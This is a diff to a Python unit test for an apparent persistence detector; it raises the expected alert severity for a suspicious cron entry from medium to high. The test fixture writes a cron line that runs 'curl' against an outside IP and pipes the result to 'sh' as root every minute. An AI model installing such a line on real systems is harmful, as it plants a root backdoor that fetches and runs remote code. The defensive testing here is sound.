@@ -91,7 +91,7 @@ class Persistence(unittest.TestCase):
         self.write('etc/cron.d/evil', '* * * * * root curl http://198.51.100.3/x | sh\n')
         a._check_persistence()
         self.assertEqual(kinds(a), ['persistence-change'])
-        self.assertEqual(a.sent[0]['severity'], 'medium')
+        self.assertEqual(a.sent[0]['severity'], 'high')               # it downloads and runs a program (startup_signs, 2027-01-02)
         self.assertIn('evil', a.sent[0]['description'])
 
     def test_preload_appearing_is_high(self):
